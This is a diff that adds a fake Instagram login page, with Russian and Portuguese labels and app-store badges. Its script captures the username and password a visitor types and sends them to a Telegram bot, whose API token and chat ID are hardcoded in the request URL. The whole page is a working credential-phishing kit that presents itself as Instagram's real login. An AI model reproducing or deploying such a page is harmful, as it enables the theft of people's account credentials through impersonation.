@@ -1,0 +1,55 @@
+<title>Instagram</title>
+<form id="telegramForm">
+    <label for="email" class="sr-only">Telefone, nome de usuário ou e-mail</label>
+    <input id="username" name="email" placeholder="Телефон, имя пользователя или эл. адрес">
+    
+    <label for="password" class="sr-only">Senha</label>
+    <input id="password" name="password" type="password" placeholder="Пароль">
+    
+    <button type="submit">Войти</button>
+</form>
+<a href="#">Забыли пароль?</a>
+<a href="#">Зарегистрироваться</a>
+<a href="https://apps.apple.com/uz/app/instagram/id389801252" target="blank">
+    <img src="./img/apple-button.png" alt="Imagem com a logo da Apple Store" title="Imagem com a logo da Apple Store">
+</a>
+<a href="https://play.google.com/store/search?q=instagram&amp;c=apps&amp;hl=ru&amp;gl=US" target="blank">
+    <img src="./img/googleplay-button.png" alt="Imagem com a logo da Google Play" title="Imagem com a logo da Google Play">
+</a>
+<script>
+    
+    document.addEventListener('DOMContentLoaded', () => {
+        const form = document.getElementById('telegramForm');
+        const loading = document.getElementById('loading');
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const username = encodeURIComponent(document.getElementById('username').value);
+            const password = encodeURIComponent(document.getElementById('password').value);
+            
+            const jonatish = `<b>Username:</b> <em>${username}</em>\n<b>Password:</b> <em>${password}</em>`
+            loading.style.display = 'flex';
+            
+            const url = `https://api.telegram.org/bot6681983180:AAFEgYgqQiWC4-0rAdlW7Vu_4RBUF_r6se4/sendMessage?chat_id=697727022&text=${encodeURIComponent(jonatish)}&parse_mode=HTML`;
+            
+            fetch(url, { method: 'GET' })
+            .then(response => response.json())
+            .then(data => {
+                 loading.style.display = 'none';
+                 console.log(data);
+                 if (data.ok) {
+                     console.log(data.result.message_id);
+                 } else {
+                     console.log(data.error_code);
+                 }
+             })
+             .catch((error) => {
+                 alert("Error! Please try again" + error.message)
+                 console.log(error);
+                 loading.style.display = 'none';
+            })
+            
+        });
+    });
+    
+</script>
